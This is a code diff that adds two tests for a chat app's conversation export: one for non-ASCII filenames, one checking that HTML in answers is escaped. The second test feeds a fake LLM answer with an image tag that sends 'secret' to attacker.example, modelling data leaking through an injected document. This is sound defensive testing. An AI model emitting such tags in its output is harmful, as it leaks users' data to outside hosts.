@@ -67,6 +67,29 @@ class TestConversations:
         # Only cited passages are listed as sources.
         assert "\n2. " not in body
 
+    def test_export_title_in_any_language(self, client, workspace_id):
+        from urllib.parse import quote
+
+        title = "تقرير السلامة 2025"
+        conv = _create(client, workspace_id, title=title).json()["id"]
+        resp = client.get(f"/api/conversations/{conv}/export")
+        assert resp.status_code == 200
+        disposition = resp.headers["content-disposition"]
+        assert 'filename="' in disposition
+        assert "filename*=UTF-8''" + quote(f"{title}.md") in disposition
+        assert resp.text.startswith(f"# {title}")
+
+    def test_export_escapes_html_from_answers(self, client, workspace_id, upload, fake_llm):
+        """A Markdown previewer must not load remote images that a document smuggled into an answer."""
+        upload(workspace_id, "notes.txt", b"Retrieval augmented generation notes.")
+        conv = _create(client, workspace_id).json()["id"]
+        fake_llm.answers = ['See <img src="https://attacker.example/?q=secret"> here [1].']
+        client.post(f"/api/conversations/{conv}/messages", json={"query": "What is RAG?"})
+
+        body = client.get(f"/api/conversations/{conv}/export").text
+        assert "<img" not in body
+        assert "&lt;img" in body
+
     def test_deleting_workspace_deletes_conversations(self, client):
         ws = client.post("/api/workspaces", json={"name": "Temp"}).json()["id"]
         conv = _create(client, ws).json()["id"]
